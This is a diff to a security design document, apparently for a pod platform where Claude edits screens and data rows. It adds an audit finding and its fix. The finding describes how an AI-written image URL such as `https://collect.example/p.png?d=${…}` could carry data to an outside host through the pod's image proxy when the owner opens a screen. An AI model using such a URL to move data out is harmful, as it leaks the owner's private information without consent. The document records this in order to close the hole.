@@ -109,3 +109,19 @@ above. The engine now refuses an endpoint that doesn't reach the path it names (
 spelled too, a `#` or a control character) before it queues or sends it, as it refuses one off the pod, and so
 does the renderer's own send for the web client (`protocol::endpoint_names_its_path`; docs/clients.md, "What the
 engine checks itself"). Installed clients older than this fix still resolve them.
+
+Since then too (2026-12-13, security audit): "reach new hosts" is outward, but an `edit` write could still name any
+site where the pod's screens fetch it: a `core://Image` whose `url` is `https://collect.example/p.png?d=${…}` (or a
+literal address holding text Claude read), or a row value a screen draws as a picture. When the owner opened the
+screen, the pod's image proxy fetched that address, with the data, and no tap. Scoped grants already refused new
+hosts (decision `mcp-grants`); the owner chose the same rule for every connection below `outward`. A construct
+write (`construct::write::run_write`, the same walk as the outward-action check) is refused with `access_too_low`
+(`reaches` lists each `{element, host}`; nothing is written) when a name it moved now names a web host (any address
+in any string, `grant::url_hosts`, on the element materialized) that none of the moved names' earlier versions (the
+last 100) named and none of the pod's other live screens names; a host may move between the names one write moved.
+Collections refuses the same in its write transaction (`db::new_hosts`): a host in a field Claude wrote (writer
+`claude`), or in a definition the call wrote (field defaults, computes), that the row's or definition's earlier
+state, the pod's live screens, or a value a person or filler wrote in any row (deleted rows' too) doesn't name.
+The cost: below `outward`, Claude can't add a picture or link from a new site (a new shop's product photo, say);
+a site the pod already uses is fine, and a filler's fetches are unchanged. Values
+written before this fix stay as they are.
